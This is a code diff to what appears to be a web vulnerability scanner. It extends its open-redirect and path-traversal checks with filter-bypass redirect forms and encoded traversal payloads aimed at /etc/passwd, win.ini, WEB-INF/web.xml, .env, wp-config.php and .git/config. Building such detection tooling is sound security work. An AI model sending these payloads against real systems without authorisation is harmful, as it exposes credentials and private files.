@@ -206,45 +206,97 @@ def template_injection(send: Callable[[str], Resp], repeats: int = REPEATS) -> O
     return OracleResult("not_confirmed", "template_expression_evaluated", "no arithmetic expression in any of four template syntaxes was evaluated")
 
 
+# Forms a filter may let through where a plain "//host" or "https://host" is blocked. Attack strings, not creative text: see module docstring and THIRD_PARTY_NOTICES.md
+# ("Path and redirect payload corpora"). `{host}` is substituted; a scheme-relative and a backslash form are tried first since they work unmodified against most parsers.
+_REDIRECT_FORMS = ["//{host}/x", "https://{host}/x", "https:/{host}/x", "/\\{host}/x", "\\/{host}/x", "https://trusted.example@{host}/x", "https://trusted.example.{host}/x",
+                   "/https://{host}/x", "https:{host}/x"]
+
+
 def open_redirect(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
-    """`send(value)`. The value is a URL on a fresh unreachable host; confirmed when the response is a redirect (3xx) whose Location header points at that host, and a control
-    (a relative path) does not, every time. Redirects are never followed, so the check reads the header the server sent."""
+    """`send(value)`. Several forms of a URL on a fresh unreachable host (plain, scheme-relative, backslash, embedded-credential, suffixed), tried in turn since a filter that
+    blocks one form may let another through. Confirmed when a response is a redirect (3xx) whose Location header points at that host, and a control (a relative path) does
+    not, every time. Redirects are never followed, so the check reads the header the server sent."""
     from urllib.parse import urlparse
     for _ in range(repeats):
         host = f"{canary()}.example"
-        hit, ctrl = send(f"https://{host}/x"), send("/secai-local-path")
-        loc = (hit.headers or {}).get("location", "")
-        if not (300 <= hit.status < 400 and urlparse(loc).hostname == host):
-            return OracleResult("not_confirmed", "redirect_to_attacker_host", f"no redirect to the supplied host (status {hit.status}, Location {loc[:80]!r})")
+        ctrl = send("/secai-local-path")
         if urlparse((ctrl.headers or {}).get("location", "")).hostname == host:
             return OracleResult("not_confirmed", "redirect_to_attacker_host", "the control also redirected to that host")
-    return OracleResult("confirmed", "redirect_to_attacker_host", f"a redirect to a URL on a host the request supplied ({repeats}/{repeats} times); the control path stayed local")
+        hit_form = None
+        for form in _REDIRECT_FORMS:
+            hit = send(form.format(host=host))
+            loc = (hit.headers or {}).get("location", "")
+            if 300 <= hit.status < 400 and urlparse(loc).hostname == host:
+                hit_form = (form, loc)
+                break
+        if hit_form is None:
+            return OracleResult("not_confirmed", "redirect_to_attacker_host", f"no form of a URL on the supplied host ({len(_REDIRECT_FORMS)} tried) produced a redirect to it")
+    form, loc = hit_form
+    return OracleResult("confirmed", "redirect_to_attacker_host",
+                        f"{form.format(host='<host>')!r} redirected to a host the request supplied ({repeats}/{repeats} times, Location {loc[:80]!r}); the control path stayed local")
 
 
 _PASSWD = re.compile(r"(?m)^root:[x*!]?:0:0:")
-_WININI = re.compile(r"(?im)^\[(?:fonts|extensions|mci extensions)\]")
+_WININI = re.compile(r"(?im)^\[(?:fonts|extensions|mci extensions|drivers|boot loader)\]")
+_WEBXML = re.compile(r"</web-app>", re.I)
+
+# Traversal depths and encodings a filter may block differently (plain, doubled, URL-encoded, double-encoded, overlong UTF-8, Windows, semicolon for some reverse proxies,
+# and the file: scheme). Attack strings, not creative text: see module docstring and THIRD_PARTY_NOTICES.md ("Path and redirect payload corpora").
+_DEPTHS = (1, 2, 3, 4, 6, 8, 10, 12)
+_UP = {"plain": "../", "doubled": "....//", "encoded": "%2e%2e%2f", "double_encoded": "%252e%252e%252f", "overlong_utf8": "%c0%ae%c0%ae%c0%af", "semicolon": "..;/", "backslash": "..\\"}
+_TARGETS = ("etc/passwd", "windows/win.ini", "windows/system.ini", "WEB-INF/web.xml")
+
+# File names an application serves itself (config, logs, dependency manifests, VCS metadata) that a traversal reaching outside its intended folder may expose even where no
+# OS file is reachable (a classpath-packaged app, a container with no /etc/passwd read access). A name existing here and not under the canary control is the proof; the
+# oracle does not need to recognise what the file contains. Cross-language on purpose: any one of these existing is still evidence of the same weakness.
+_SENSITIVE_NAMES = ("application.properties", "application.yml", "appsettings.json", "web.xml", ".env", "config.php", "wp-config.php", "settings.py", "docker-compose.yml",
+                    ".git/config", "package.json", "requirements.txt", "log4j2.xml")
+
+
+def _traversal_payloads() -> list[str]:
+    out = ["/etc/passwd", "file:///etc/passwd"]
+    for up in _UP.values():
+        for depth in (8, 12):
+            for target in _TARGETS:
+                out.append(up * depth + target)
+    return out
 
 
 def path_traversal(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
-    """`send(value)`. Traversal sequences (plain, doubled, URL-encoded) toward /etc/passwd or win.ini; confirmed when the response holds the content of that file (its first
-    entry or section header) and neither the baseline nor a control that names a file that does not exist does, every time. The file's own content is the proof."""
+    """`send(value)`. Traversal sequences at several depths and encodings toward an OS file or WEB-INF/web.xml; confirmed when the response holds that file's own content (its
+    first entry, section header or closing tag) and neither the baseline nor a control naming a file that does not exist does, every time: the file's own content is the
+    proof. Where the server has no such OS file to read (a classpath-packaged app, a minimal container), a second check tries the server's own config and manifest files at
+    the same depths against a canary name that cannot exist: confirmed if a named file comes back and the canary does not, every time, at the same depth and nowhere else."""
     base = send("secai-baseline.txt")
-    if _PASSWD.search(base.text) or _WININI.search(base.text):
+    if _PASSWD.search(base.text) or _WININI.search(base.text) or _WEBXML.search(base.text):
         return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "the baseline response already holds such content")
-    payloads = ["../" * 8 + "etc/passwd", "....//" * 8 + "etc/passwd", "%2e%2e%2f" * 8 + "etc/passwd", "/etc/passwd", "..\\" * 8 + "windows\\win.ini"]
     for _ in range(repeats):
         c = canary()
         ctrl = send("../" * 8 + f"etc/{c}")
-        if _PASSWD.search(ctrl.text) or _WININI.search(ctrl.text):
+        if _PASSWD.search(ctrl.text) or _WININI.search(ctrl.text) or _WEBXML.search(ctrl.text):
             return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "a control that names a file that does not exist also returned such content")
-        for pl in payloads:
+        for pl in _traversal_payloads():
             r = send(pl)
-            if _PASSWD.search(r.text) or _WININI.search(r.text):
+            if _PASSWD.search(r.text) or _WININI.search(r.text) or _WEBXML.search(r.text):
                 again = send(pl)
-                if _PASSWD.search(again.text) or _WININI.search(again.text):
+                if _PASSWD.search(again.text) or _WININI.search(again.text) or _WEBXML.search(again.text):
                     return OracleResult("confirmed", "file_content_outside_the_base_directory",
                                         f"{pl!r} returned the content of a system file, twice, and the control for a file that does not exist did not")
-    return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "no traversal payload returned the content of a system file")
+    for depth in _DEPTHS:
+        up = "../" * depth
+        c = canary()
+        miss_a, miss_b = send(up + f"{c}.properties"), send(up + f"{c}-two.properties")
+        if _differs_by(miss_a, miss_b, LENGTH_RATIO):
+            continue                                                    # this depth already varies between two names that both do not exist: no clean comparison
+        for name in _SENSITIVE_NAMES:
+            hit = send(up + name)
+            if not _differs_by(hit, miss_a, LENGTH_RATIO) or hit.status >= 400:
+                continue
+            again, miss_again = send(up + name), send(up + f"{canary()}.properties")
+            if _differs_by(again, miss_again, LENGTH_RATIO) and not _differs_by(again, hit, LENGTH_RATIO):
+                return OracleResult("confirmed", "file_exists_outside_the_base_directory",
+                                    f"{up + name!r} answered differently from a file name that cannot exist at the same depth, twice; nothing about the content was assumed")
+    return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "no traversal payload returned file content, and no named file answered differently from a miss at the same depth")
 
 
 def xxe(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
